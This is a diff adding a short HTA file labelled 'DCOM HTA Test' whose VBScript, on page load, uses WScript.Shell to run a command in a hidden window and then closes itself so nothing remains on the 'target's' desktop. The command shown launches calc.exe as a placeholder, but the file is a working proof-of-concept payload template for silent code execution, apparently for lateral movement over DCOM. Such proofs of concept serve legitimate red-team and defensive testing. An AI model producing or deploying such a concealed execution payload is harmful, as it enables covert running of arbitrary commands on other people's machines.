@@ -1,0 +1,18 @@
+<html>
+<head>
+<script language="VBScript">
+    Sub Window_OnLoad
+        ' Create the shell object
+        Set shell = CreateObject("WScript.Shell")
+        ' Run the command (0 hides the window, True waits for it to finish)
+        shell.Run "cmd.exe /c calc.exe", 0, True
+        ' Close the HTA window so it doesn't stay open on the target's desktop
+        Self.Close
+    End Sub
+</script>
+</head>
+<body>
+    <h3>DCOM HTA Test</h3>
+    <p>Processing payload...</p>
+</body>
+</html>
